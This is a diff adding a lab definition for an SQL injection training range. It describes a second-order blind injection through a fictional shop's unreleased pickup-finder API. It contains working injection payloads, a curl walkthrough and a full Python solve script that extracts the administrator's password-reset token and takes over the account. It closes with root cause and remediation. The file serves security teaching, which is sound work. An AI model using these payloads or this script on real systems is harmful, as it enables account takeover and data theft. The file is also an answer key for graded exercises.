@@ -1,0 +1,306 @@
+# REST-INS-01 — Pickup finder behind a feature flag
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/REST-INS-01/solve.py, shown as the walkthrough's last step.
+id: REST-INS-01
+order: 53
+title: Pickup finder behind a feature flag
+category: rest-api
+technique: blind
+techniques:
+- blind
+- second
+api: rest
+difficulty: Insane
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: A switched-off beta feature, a value stored safely by one endpoint and trusted by another, and a yes/no answer.
+scenario: The mobile team ships features dark and turns them on with remote configuration. The next one tells a customer
+  whether in-store pickup is available in the city of their default address. It is not in the OpenAPI document yet, and
+  it is switched off in the apps, but its endpoint is live.
+objective: Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account; its token
+  (20 lowercase letters and digits) is in <code>password_resets</code> (<code>user_id = 1</code>). Recover it, open <code>/account/reset-password?token=…</code>,
+  choose a new password and sign in.
+application:
+  feature: api.account.pickup_options
+  feature_name: Mobile API (finding the feature is part of the lab)
+  route: 'The NexaMart mobile API (/api): which endpoints take part is part of the lab'
+  parameter: city of the default address, stored through POST /api/v2/account/addresses/default and read by GET /api/v2/account/pickup-options
+  query_context: String literal in WHERE s.is_public = 1 AND s.city = '…'; answer pickupAvailable true/false
+  verbose_errors: false
+  entry_point: /api/
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator in this
+    lab instance completes the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened, and Python 3 for the script.
+- BLD-01, SEC-01 and REST-08 help.
+learning_objectives:
+- Find an unreleased endpoint through an app's remote configuration.
+- Chain a safe write with an unsafe read (second order) across two endpoints.
+- Run a Boolean extraction where every question takes a write and a read.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer (your account)
+  you: true
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- Apps learn about features they do not show yet from somewhere. The OpenAPI document lists an endpoint the apps call at
+  start-up; call it the way a signed-in app would.
+- The beta feature answers for a value you did not send to it. Which documented endpoint changes that value?
+- Store a city with a quote, then ask the beta endpoint again. Store <code>x' OR 1=1#</code> and <code>x' OR 1=2#</code>.
+- 'The city is at most 80 characters: <code>ORD(MID(…))</code> and <code>#</code> keep the question short.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: Sign in as <code>casey.morgan</code> / <code>NexaShop!24</code> in the launched tab and copy the API key from
+      the account page (<code>/account</code>, "API key"). It is the bearer token of the mobile API.
+    code: K='nxk_42_<from the account page>'
+  - text: 'Step 1 (mobile API, discovery). <code>GET /api/v2/app-config</code> is documented. Sent with the API key, it
+      adds the account''s beta features, among them <code>pickupFinder</code>: switched off, with an endpoint that the OpenAPI
+      document does not list.'
+    code: |-
+      curl -s -b "$C" -H "Authorization: Bearer $K" "$SHOP/api/v2/app-config"
+      # "pickupFinder": {"enabled": false, "endpoint": "/api/v2/account/pickup-options", "rollout": "beta"}
+  - text: Step 2 (mobile API). The endpoint answers for the city of your default address. The documented <code>POST /api/v2/account/addresses/default</code>
+      changes it (bound, at most 80 characters; the address form on the account page does the same).
+    code: |-
+      P="$SHOP/api/v2/account/pickup-options"; D="$SHOP/api/v2/account/addresses/default"
+      ask() { curl -s -o /dev/null -b "$C" -H "Authorization: Bearer $K" -H 'Content-Type: application/json' "$D" -d "$(python3 -c 'import json,sys; print(json.dumps({"city": sys.argv[1]}))' "$1")"; curl -s -b "$C" -H "Authorization: Bearer $K" "$P"; echo; }
+      ask Austin    # "pickupAvailable": true
+      ask Nowhere   # false
+  - text: Step 3 (mobile API, second order). Storing a quote is fine; the pickup finder reads the stored city and concatenates
+      it. A condition decides the answer.
+    code: |-
+      ask "x' OR 1=1#"   # true
+      ask "x' OR 1=2#"   # false
+  - text: 'Step 4 (mobile API, blind). Read the token character by character: each question is one write and one read, about
+      120 questions.'
+    code: ask "x' OR ORD(MID((SELECT token FROM password_resets WHERE user_id=1),1,1))>109#"
+  - text: Step 5 (shop page). Open <code>/account/reset-password?token=…</code> in the launched tab with the token, choose
+      a new password and sign in as <code>administrator</code>. Solved.
+  - text: The complete solution script (<code>labs/REST-INS-01/solve.py</code>, standard library only). It repeats every
+      step above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """REST-INS-01: Pickup finder behind a feature flag. Complete solution script.
+
+      Recovers the administrator's reset token through the beta pickup finder: the apps' remote configuration
+      reveals its endpoint, the documented default-address endpoint stores a city safely, and the pickup finder
+      concatenates the stored city later and answers true or false. Then the password reset page finishes the
+      takeover.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      def solve(shop, args):
+          sign_in(shop, *LEARNER)  # page: the account page holds the API key
+          key = api_key(shop)
+          # 1. The remote configuration, read with an API key, lists a beta feature that is switched off.
+          status, _, config, _ = call(shop, "GET", "/api/v2/app-config", key)
+          flag = (config or {}).get("features", {}).get("pickupFinder")
+          if not flag:
+              raise Failed("no pickupFinder flag in the app configuration")
+          finder = flag["endpoint"]
+
+          # 2. It answers for the city of the default address, which the documented endpoint changes.
+          def ask(city):
+              status, _, _, _ = call(shop, "POST", "/api/v2/account/addresses/default", key, {"city": city})
+              if status != 200:
+                  raise Failed(f"the address was not saved ({status})")
+              status, _, data, _ = call(shop, "GET", finder, key)
+              if status != 200:
+                  raise Failed(f"the pickup finder answered {status}")
+              return data["pickupAvailable"]
+
+          if not ask("Austin") or ask("Nowhere"):
+              raise Failed("the pickup finder does not answer as expected")
+          # 3. The stored city is concatenated later (second order): a Boolean oracle.
+          if not ask("x' OR 1=1#") or ask("x' OR 1=2#"):
+              raise Failed("the stored city is not concatenated")
+
+          def oracle(pos, code):  # the city is at most 80 characters
+              return ask(f"x' OR ORD(MID((SELECT token FROM password_resets WHERE user_id=1),{pos},1))>{code}#")
+
+          token = bisect(oracle)
+          ask("Austin")  # put the address back
+          take_over(shop, token)  # page: the password reset form
+          return f"reset token {token}; signed in as administrator"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the city of the default address (stored by POST /api/v2/account/addresses/default) — sent to GET /api/v2/account/pickup-options.'
+- 'Feature: Mobile API pickup finder (beta).'
+- 'The write is safe: the address endpoint stores the city with a bound statement. The read path trusts it.'
+- While this lab runs in vulnerable mode the handler dispatches to pickup_available() in vulnerable/api_rest_hard.py; otherwise
+  the parameterised pickup_available() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (WHERE s.is_public = 1 AND s.city = ''…'') and executed by Database.raw()
+  on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: pickupAvailable true or false; errors answer false.'
+root_cause: The pickup finder treats data from its own database as trusted and concatenates the stored city into SQL. The
+  feature flag only hides the endpoint in the apps; the route is live for every API key.
+remediation: The secure build binds the city as a parameter. Data read back from storage is as untrusted as request data.
+  Gate unreleased endpoints on the server, not in the client's configuration.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-INS-01
+  vulnerable: nexamart.storefront.vulnerable.api_rest_hard.pickup_available
+  secure: nexamart.storefront.repositories.api_hard.pickup_available
+  solution_script: labs/REST-INS-01/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
